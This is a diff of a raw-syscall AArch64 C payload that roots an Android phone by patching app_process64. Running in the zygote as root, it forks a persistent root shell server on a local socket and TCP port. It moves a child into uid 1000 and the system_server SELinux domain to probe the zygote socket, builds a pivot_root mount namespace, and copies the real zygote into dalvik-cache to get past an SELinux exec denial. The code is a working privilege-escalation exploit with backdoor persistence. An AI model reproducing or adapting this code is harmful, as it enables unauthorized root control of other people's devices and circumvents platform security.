@@ -1,17 +1,27 @@
 /*
- * u466 payload v11 — hybrid flow (PuraRoot app + one adb command).
+ * u466 payload v12 — hybrid flow + v2 probes (PuraRoot app + one adb).
  *
  * uid != 0 (shell execs of the patched app_process64: am/pm wrappers)
  *     -> passthrough to the real binary (linker64 /data/local/tmp/.a64,
  *        or .origsh/.orig fallbacks).
  * uid == 0 && zygote domain (zygote restart after the crasher fires)
  *     -> 1. fork the root server child: setsid() + setcon(untrusted_app)
- *           + serve abstract \0u466 forever. Independent of the parent,
- *           so it SURVIVES the recovery exit => persistent root on a
- *           working phone.
- *     -> 2. parent polls /data/local/tmp/u466.exit (shell creates it
- *           after restoring app_process64) and exits on sight =>
- *           init restarts the REAL zygote => homescreen.
+ *           + serve abstract \0u466 + tcp39546 forever. Independent of
+ *           the parent => persistent root on a working phone.
+ *     -> 2. fork the v2 HELPER: setresuid(1000) -> setcon
+ *           system_server_startup -> setcon system_server -> listen
+ *           tcp39547 -> guarded connect /dev/socket/zygote (only when
+ *           getuid()==1000: a wrong-uid connect throws
+ *           ZygoteSecurityException which zygote does NOT catch) ->
+ *           serve the step log on tcp39547 + file .v2helper.
+ *     -> 3. fork the v2 CONTAINER: unshare(NEWNS) + rprivate, then
+ *           tmpfs on /data/system, bind /system/bin + /proc,
+ *           pivot_root — every step errno-logged and handed to a
+ *           serve-child (setcon'd untrusted, tcp39548). Mounts run
+ *           ONLY if unshare+rprivate succeeded => never touch the
+ *           host namespace. Private ns lives on with the child.
+ *     -> 4. parent polls for the shell's restore of app_process64 and
+ *           execs the REAL zygote => homescreen.
  *
  * No libc: raw AArch64 syscalls only.
  */
@@ -53,6 +63,7 @@ static void wstr(int fd, const char *s)
 
 #define AT_FDCWD ((ul)-100)
 #define O_WRCREATE2 (1 | 64 | 1024)	/* O_WRONLY|O_CREAT|O_APPEND */
+#define O_WRT (1 | 64 | 512)		/* O_WRONLY|O_CREAT|O_TRUNC */
 
 static char **g_envp;
 
@@ -136,6 +147,461 @@ static void hang(void)
 	}
 }
 
+/* ===================== v2 probe infrastructure ===================== */
+
+static char vlog[4096];
+static int vln;
+static const char *vpath;	/* per-role breadcrumb file (set at entry) */
+static int vpipe = -1;		/* container parent: pipe to serve-child */
+
+static void vapp(const char *s)
+{
+	long n = slen(s), i;
+
+	if (vln + n >= (long)sizeof(vlog))
+		return;			/* full: drop, never overflow */
+	for (i = 0; i < n; i++)
+		vlog[vln + i] = s[i];
+	vln += (int)n;
+}
+
+static void vnum(long v)
+{
+	char t[24];
+	int i = 23;
+	unsigned long u;
+
+	t[23] = 0;
+	if (v < 0) {
+		vapp("-");
+		u = (unsigned long)(-v);
+	} else {
+		u = (unsigned long)v;
+	}
+	if (u == 0) {
+		vapp("0");
+		return;
+	}
+	while (u && i > 0) {
+		t[--i] = (char)('0' + (u % 10));
+		u /= 10;
+	}
+	vapp(t + i);
+}
+
+static void vfile(const char *path);
+
+/* r<0 from sc() is -errno: log it verbatim (P40pro lesson: every step).
+ * Also persists the full log after EVERY step so a dying process leaves
+ * its last completed step on disk (read back via the terminal: appdomain
+ * holds system_data_file read). */
+static void vstep(const char *name, long r)
+{
+	vapp(name);
+	if (r < 0) {
+		vapp("=ERR-");
+		vnum(-r);
+	} else {
+		vapp("=OK");
+	}
+	vapp("\n");
+	if (vpath)
+		vfile(vpath);
+	if (vpipe >= 0)
+		(void)sc(64, (ul)vpipe, (ul)vlog, (ul)vln, 0, 0, 0);
+}
+
+static long setcon_ctx(const char *ctx)
+{
+	int fd = (int)sc(56, AT_FDCWD, (ul)"/proc/self/attr/current", 1, 0,
+			  0, 0);	/* O_WRONLY */
+	long r;
+
+	if (fd < 0)
+		return fd;
+	r = sc(64, (ul)fd, (ul)ctx, (ul)slen(ctx), 0, 0, 0);
+	(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
+	return r;
+}
+
+static void vctx(const char *tag)
+{
+	char b[72];
+	long n, i;
+	int fd = (int)sc(56, AT_FDCWD, (ul)"/proc/self/attr/current", 0, 0,
+			  0, 0);
+
+	vapp(tag);
+	vapp(" ctx=");
+	if (fd < 0) {
+		vapp("openERR-");
+		vnum(-fd);
+		vapp("\n");
+		return;
+	}
+	n = sc(63, (ul)fd, (ul)b, 71, 0, 0, 0);
+	(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
+	if (n <= 0) {
+		vapp("readERR\n");
+		return;
+	}
+	for (i = 0; i < n && b[i] && b[i] != '\n'; i++) {
+		char c[2];
+
+		c[0] = b[i];
+		c[1] = 0;
+		vapp(c);
+	}
+	vapp("\n");
+}
+
+static long mkd(const char *p)
+{
+	return sc(34, AT_FDCWD, (ul)p, 0755, 0, 0, 0);	/* mkdirat */
+}
+
+/* bind 127.0.0.1:port + listen; returns fd or -errno (caller logs). */
+static long tcp_listen(int port)
+{
+	long s, r;
+	char b[16];
+	int i;
+
+	s = sc(198, 2, 1, 0, 0, 0, 0);	/* AF_INET, SOCK_STREAM */
+	if (s < 0)
+		return s;
+	for (i = 0; i < 16; i++)
+		b[i] = 0;
+	b[0] = 2;			/* AF_INET */
+	b[2] = (char)((port >> 8) & 0xff);
+	b[3] = (char)(port & 0xff);
+	b[4] = 127;
+	b[7] = 1;
+	r = sc(200, (ul)s, (ul)b, 16, 0, 0, 0);
+	if (r < 0) {
+		(void)sc(57, (ul)s, 0, 0, 0, 0, 0);
+		return r;
+	}
+	r = sc(201, (ul)s, 8, 0, 0, 0, 0);
+	if (r < 0) {
+		(void)sc(57, (ul)s, 0, 0, 0, 0, 0);
+		return r;
+	}
+	return s;
+}
+
+static void serve_log(long lfd)
+{
+	/* ignore SIGPIPE: a client that disconnects mid-write must not
+	 * kill the log server (rt_sigaction, sa_handler=SIG_IGN). */
+	{
+		long sa[4];
+
+		sa[0] = 1;
+		sa[1] = 0;
+		sa[2] = 0;
+		sa[3] = 0;
+		(void)sc(134, 13, (ul)sa, 0, 8, 0, 0);
+	}
+	for (;;) {
+		long c = sc(202, (ul)lfd, 0, 0, 0, 0, 0);
+
+		if (c >= 0) {
+			(void)sc(64, (ul)c, (ul)vlog, (ul)vln, 0, 0, 0);
+			(void)sc(57, (ul)c, 0, 0, 0, 0, 0);
+		} else {
+			long ts[2];
+
+			ts[0] = 1;
+			ts[1] = 0;
+			(void)sc(101, (ul)ts, 0, 0, 0, 0, 0);
+		}
+	}
+}
+
+static void vfile(const char *path)
+{
+	int fd = (int)sc(56, AT_FDCWD, (ul)path, O_WRT, 0644, 0, 0);
+
+	if (fd >= 0) {
+		(void)sc(52, (ul)fd, 0644, 0, 0, 0, 0);	/* fchmod: umask
+							 * is 0077 here */
+		(void)sc(64, (ul)fd, (ul)vlog, (ul)vln, 0, 0, 0);
+		(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
+	}
+}
+
+/* breadcrumb channel: /dev/kmsg, readable via dmesg (v4-proven). Write
+ * the whole vlog line-by-line so the LAST entry before a death shows
+ * exactly which step completed. */
+static void ksync(void)
+{
+	int fd = (int)sc(56, AT_FDCWD, (ul)"/dev/kmsg", 1, 0, 0, 0);
+	int i, ls = 0;
+
+	if (fd < 0)
+		return;
+	for (i = 0; i <= vln; i++) {
+		if (i == vln || vlog[i] == '\n') {
+			if (i > ls)
+				(void)sc(64, (ul)fd, (ul)(vlog + ls),
+					 (ul)(i - ls + 1), 0, 0, 0);
+			ls = i + 1;
+		}
+	}
+	(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
+}
+
+static void kline(const char *s)
+{
+	int fd = (int)sc(56, AT_FDCWD, (ul)"/dev/kmsg", 1, 0, 0, 0);
+
+	if (fd >= 0) {
+		(void)sc(64, (ul)fd, (ul)s, (ul)slen(s), 0, 0, 0);
+		(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
+	}
+}
+
+/*
+ * HELPER: lands uid1000 + system_server domain (all three transitions
+ * policy-verified), then opens two channels:
+ *  - tcp39547 log server (system_server self-tcp + name_bind verified)
+ *  - /data/local/tmp/.v2helper file (binderservicedomain attr -> write)
+ * and probes the real zygote socket with the uid==1000 hard guard.
+ */
+static void v2_helper(void)
+{
+	long r, uid, s;
+
+	(void)sc(157, 0, 0, 0, 0, 0, 0);	/* setsid */
+	vpath = "/data/system/.v2helper";
+	vapp("v2 helper start\n");
+	kline("v2h: start\n");
+	vfile(vpath);
+	uid = sc(174, 0, 0, 0, 0, 0, 0);	/* getuid */
+	vapp("uid0=");
+	vnum(uid);
+	vapp("\n");
+
+	/* gid first (caps still full), then uid (drops caps: not needed
+	 * after — bind is >1024, setcon/connect need no capability). */
+	r = sc(149, 1000, 1000, 1000, 0, 0, 0);	/* setresgid */
+	vstep("setresgid1000", r);
+	r = sc(147, 1000, 1000, 1000, 0, 0, 0);	/* setresuid */
+	vstep("setresuid1000", r);
+	uid = sc(174, 0, 0, 0, 0, 0, 0);
+	vapp("uid1=");
+	vnum(uid);
+	vapp("\n");
+	ksync();
+
+	r = setcon_ctx("u:r:system_server_startup:s0");
+	vstep("setcon_startup", r);
+	r = setcon_ctx("u:r:system_server:s0");
+	vstep("setcon_system_server", r);
+	vctx("helper");
+	ksync();
+
+	s = tcp_listen(39547);
+	vstep("listen39547", s);
+	ksync();
+	if (s < 0) {
+		vfile(vpath);
+		hang();
+	}
+
+	/* zygote socket probe — HARD GUARD: only at uid1000. The fd is
+	 * held open on success (no close => no EOF => zygote's read loop
+	 * never fires on us; failed connects are closed, harmless). */
+	if (uid == 1000) {
+		char ua[24];
+		const char *zp = "/dev/socket/zygote";
+		long i, lastr = 0;
+		int tries;
+
+		for (i = 0; i < 24; i++)
+			ua[i] = 0;
+		ua[0] = 1;		/* AF_UNIX */
+		for (i = 0; zp[i]; i++)
+			ua[2 + i] = zp[i];
+		ua[2 + i] = 0;
+		for (tries = 1; tries <= 30; tries++) {
+			long c = sc(198, 1, 1, 0, 0, 0, 0);
+
+			if (c < 0) {
+				lastr = c;
+				break;
+			}
+			r = sc(203, (ul)c, (ul)ua, (ul)(2 + i + 1), 0, 0, 0);
+			if (r >= 0) {
+				vapp("zygote_connect=OK try=");
+				vnum(tries);
+				vapp(" (fd held open)\n");
+				break;
+			}
+			lastr = r;
+			(void)sc(57, (ul)c, 0, 0, 0, 0, 0);
+			{
+				long ts[2];
+
+				ts[0] = 1;
+				ts[1] = 0;
+				(void)sc(101, (ul)ts, 0, 0, 0, 0, 0);
+			}
+		}
+		if (tries > 30) {
+			vapp("zygote_connect=ERR-");
+			vnum(-lastr);
+			vapp(" after 30 tries\n");
+		}
+	} else {
+		vapp("zygote_connect SKIPPED (uid!=1000)\n");
+	}
+
+	ksync();
+	vfile(vpath);
+	kline("v2h: serving\n");
+	serve_log(s);
+}
+
+/*
+ * CONTAINER: private mount-namespace probe. All mounts are gated on
+ * unshare+make-rprivate having succeeded, so the host namespace can
+ * never be affected. The serve-child is forked BEFORE any mount work:
+ * it keeps the host root view (per-process fs_struct), setcons, binds
+ * tcp39548 and relays the parent's log over a pipe.
+ */
+static void v2_container(void)
+{
+	long r, pid;
+	int pr[2];
+
+	(void)sc(157, 0, 0, 0, 0, 0, 0);	/* setsid */
+	vpath = "/sdcard/v2c.log";
+	vapp("v2 container start\n");
+	kline("v2c: start\n");
+	vfile(vpath);
+
+	r = sc(59, (ul)pr, 0, 0, 0, 0, 0);	/* pipe2 */
+	vstep("pipe2", r);
+	vpipe = pr[1];
+	ksync();
+	if (r < 0) {
+		sc(93, 1, 0, 0, 0, 0, 0);
+		return;
+	}
+
+	r = sc(97, 0x20000, 0, 0, 0, 0, 0);	/* unshare(CLONE_NEWNS) */
+	vstep("unshare_NEWNS", r);
+	if (r == 0) {
+		r = sc(40, 0, (ul)"/", 0, 0x44000, 0, 0);	/* MS_REC|MS_PRIVATE */
+		vstep("make_rprivate", r);
+	}
+	if (r != 0)
+		vapp("mounts SKIPPED (unsafe without private ns)\n");
+	ksync();
+
+	pid = sc(220, 17, 0, 0, 0, 0, 0);	/* fork serve-child */
+	if (pid == 0) {
+		long s;
+
+		(void)sc(57, (ul)pr[1], 0, 0, 0, 0, 0);	/* close write */
+		vpath = "/sdcard/v2d.log";
+		kline("v2c: child branch\n");
+		vfile(vpath);
+		r = setcon_ctx("u:r:untrusted_app:s0");
+		vstep("child_setcon_untrusted", r);
+		vctx("child");
+		ksync();
+		s = tcp_listen(39548);
+		vstep("child_listen39548", s);
+		ksync();
+		/* collect the parent's log (blocks until parent's EOF) */
+		for (;;) {
+			char tb[1024];
+			long n = sc(63, (ul)pr[0], (ul)tb, 1024, 0, 0, 0);
+			long i;
+
+			if (n <= 0)
+				break;
+			for (i = 0; i < n && vln < (long)sizeof(vlog) - 1; i++)
+				vlog[vln++] = tb[i];
+		}
+		if (s < 0) {
+			kline("v2c: child listen FAILED\n");
+			vfile(vpath);
+			hang();
+		}
+		kline("v2c: child serving\n");
+		serve_log(s);
+	}
+	(void)sc(57, (ul)pr[0], 0, 0, 0, 0, 0);	/* parent: close read */
+
+	if (r == 0) {	/* unshare+rprivate ok (r holds rprivate result) */
+		/* context= => fresh inodes get sid tmpfs (add_name +
+		 * mounton both held on tmpfs by zygote); else plain. */
+		long t = sc(40, (ul)"tmpfs", (ul)"/data/system",
+			    (ul)"tmpfs", 0,
+			    (ul)"mode=0755,context=u:object_r:tmpfs:s0", 0);
+
+		vstep("tmpfs_context", t);
+		if (t < 0) {
+			t = sc(40, (ul)"tmpfs", (ul)"/data/system",
+			      (ul)"tmpfs", 0, (ul)"mode=0755", 0);
+			vstep("tmpfs_plain", t);
+		}
+		ksync();
+		t = mkd("/data/system/.old");
+		vstep("mkdir_old", t);
+		t = mkd("/data/system/bin");
+		vstep("mkdir_bin", t);
+		t = mkd("/data/system/proc");
+		vstep("mkdir_proc", t);
+		t = sc(40, (ul)"/system/bin", (ul)"/data/system/bin", 0,
+		       0x1000, 0, 0);	/* MS_BIND */
+		vstep("bind_bin", t);
+		t = sc(40, (ul)"/proc", (ul)"/data/system/proc", 0, 0x1000, 0, 0);
+		vstep("bind_proc", t);
+		ksync();
+		t = sc(41, (ul)"/data/system", (ul)"/data/system/.old",
+		       0, 0, 0, 0);
+		vstep("pivot_root", t);
+		t = sc(49, (ul)"/", 0, 0, 0, 0, 0);
+		vstep("chdir_root", t);
+		{
+			int fd = (int)sc(56, AT_FDCWD,
+					 (ul)"/bin/app_process64", 0, 0, 0, 0);
+
+			vstep("open_bin_app64", (long)fd);
+			if (fd >= 0)
+				(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
+		}
+		vctx("container_pre_setcon");
+		ksync();
+		t = setcon_ctx("u:r:untrusted_app:s0");
+		vstep("container_setcon", t);
+		vctx("container_post_setcon");
+		ksync();
+	}
+
+	/* hand the accumulated log to the serve-child, then leave: the
+	 * child (and the private ns it holds) outlive us. */
+	if (pid > 0) {
+		long off = 0;
+
+		while (off < vln) {
+			long n = sc(64, (ul)pr[1], (ul)(vlog + off),
+				   (ul)(vln - off), 0, 0, 0);
+
+			if (n <= 0)
+				break;
+			off += n;
+		}
+	}
+	(void)sc(57, (ul)pr[1], 0, 0, 0, 0, 0);
+	sc(93, 0, 0, 0, 0, 0, 0);	/* exit(0) */
+}
+
 /*
  * Root shell server on abstract \0u466 (v8-proven body). Runs in the
  * forked child AFTER setsid(): survives the parent's recovery exit.
@@ -152,7 +618,12 @@ static void server_loop(void)
 		short rev;
 	} fds[2];
 
+	vpath = "/sdcard/v2s.log";
+	vapp("server: start\n");
+	vfile(vpath);
 	setcon_untrusted();
+	vapp("server: setcon done\n");
+	vfile(vpath);
 	s = sc(198, 1, 1, 0, 0, 0, 0);	/* AF_UNIX, SOCK_STREAM */
 	sa[0] = 1;
 	sa[1] = 0;
@@ -191,6 +662,13 @@ static void server_loop(void)
 
 	if (s < 0 && t < 0)
 		sc(93, 1, 0, 0, 0, 0, 0);
+	vapp("server: listening (unix=");
+	vnum(s);
+	vapp(" tcp=");
+	vnum(t);
+	vapp(")\n");
+	vfile(vpath);
+	ksync();
 
 	for (;;) {
 		fds[0].fd = (int)s;
@@ -274,6 +752,14 @@ void pw_main(unsigned long entry_sp)
 
 		if (!in_zygote())
 			sc(93, 0, 0, 0, 0, 0, 0);	/* not zygote: done */
+		vpath = "/sdcard/v2p.log";
+		kline("v2: parent in zygote\n");
+		vfile(vpath);
+
+		/* (v11's /sys/fs/selinux/disable write removed in v12:
+		 * CONFIG_SECURITY_SELINUX_DISABLE is not set — the file's
+		 * handler is compiled out, the write never did anything.) */
+
 		r = sc(220, 17, 0, 0, 0, 0, 0);	/* fork */
 		if (r == 0) {
 			(void)sc(157, 0, 0, 0, 0, 0, 0);	/* setsid */
@@ -281,29 +767,93 @@ void pw_main(unsigned long entry_sp)
 		}
 		if (r < 0)
 			hang();
+		kline("v2: forked server\n");
+		vfile(vpath);
+
+		/* v2 probes: both forked from this zygote stage (full caps,
+		 * sys_admin/setuid/dac held here — nowhere else). */
+		r = sc(220, 17, 0, 0, 0, 0, 0);	/* fork */
+		if (r == 0)
+			v2_helper();		/* never returns */
+		kline("v2: forked helper\n");
+		vfile(vpath);
+		r = sc(220, 17, 0, 0, 0, 0, 0);	/* fork */
+		if (r == 0)
+			v2_container();		/* never returns */
+		kline("v2: forked container, polling\n");
+		vfile(vpath);
+		/* v2.4: NO RESTORE DEPENDENCY. The dwrap restore was
+		 * observed to kill every payload process (its UAF write
+		 * poisons the live instruction pages of the patched file
+		 * in page cache - skip-restore experiment, 18:04). The
+		 * patch is page-cache only: REBOOT returns stock. So:
+		 * give the children a moment to finish their binds, then
+		 * exec the REAL zygote from the saved original in this
+		 * very process (init never sees a service stop). */
+		{
+			long ts[2];
+
+			ts[0] = 2;
+			ts[1] = 0;
+			(void)sc(101, (ul)ts, 0, 0, 0, 0, 0);
+		}
+		/* v2.5: exec the real zygote from a zygote-EXECUTABLE
+		 * label. Direct .orig exec = avc-denied (shell_data_file
+		 * has no execute for zygote; that's why v2.4 fell into
+		 * the poll loop and never started the framework).
+		 * Copy into /data/dalvik-cache: zygote holds ALL perms
+		 * on dalvikcache_data_file (incl execute), creates there
+		 * inherit that type (no transition rule), and it can read
+		 * .orig (shell_data_file read is proven by the exit-file
+		 * poll). */
+		{
+			int sfd = (int)sc(56, AT_FDCWD, (ul)"/data/local/tmp/.orig",
+					   0, 0, 0, 0);	/* O_RDONLY */
+			int dfd = (int)sc(56, AT_FDCWD,
+					  (ul)"/data/dalvik-cache/.zyg",
+					  O_WRT, 0700, 0, 0);
+
+			if (sfd >= 0 && dfd >= 0) {
+				char b[4096];
+				long n;
+
+				for (;;) {
+					n = sc(63, (ul)sfd, (ul)b, 4096, 0, 0, 0);
+					if (n <= 0)
+						break;
+					if (sc(64, (ul)dfd, (ul)b, (ul)n, 0, 0, 0)
+					    != n)
+						break;
+				}
+				(void)sc(57, (ul)sfd, 0, 0, 0, 0, 0);
+				(void)sc(57, (ul)dfd, 0, 0, 0, 0, 0);
+				sc(221, (ul)"/data/dalvik-cache/.zyg",
+				   argv_ul, envp_ul, 0, 0, 0);
+				/* exec failed: fall through */
+			} else {
+				if (sfd >= 0)
+					(void)sc(57, (ul)sfd, 0, 0, 0, 0, 0);
+				if (dfd >= 0)
+					(void)sc(57, (ul)dfd, 0, 0, 0, 0, 0);
+			}
+		}
+		sc(221, (ul)"/data/local/tmp/.orig", argv_ul, envp_ul,
+		   0, 0, 0);
+		/* .orig missing/unexecutable: fall back to the old
+		 * e_type poll on the system path (restore-based). */
 		for (;;) {
 			int fd = (int)sc(56, AT_FDCWD,
 					  (ul)"/system/bin/app_process64",
 					  0, 0, 0, 0);
 
-			/* Poll OUR OWN executable: zygote reading its exe
-			 * is always allowed (no file-permission gamble).
-			 * While patched e_type == ET_EXEC (2); go.sh's
-			 * restore puts the original ET_DYN (3) back -> exit
-			 * -> init restarts the REAL zygote -> homescreen. */
 			if (fd >= 0) {
 				unsigned char t[2];
 
-				/* restored (ET_DYN)? -> exec the REAL zygote
-				 * in this very process: init never sees a
-				 * service stop, so it kills NOTHING — the
-				 * server child survives untouched. */
 				if (sc(67, (ul)fd, (ul)t, 2, 16, 0, 0) == 2 &&
 				    t[0] != 2) {
 					(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
 					sc(221, (ul)"/system/bin/app_process64",
 					   argv_ul, envp_ul, 0, 0, 0);
-					/* exec failed: keep polling */
 				} else {
 					(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
 				}
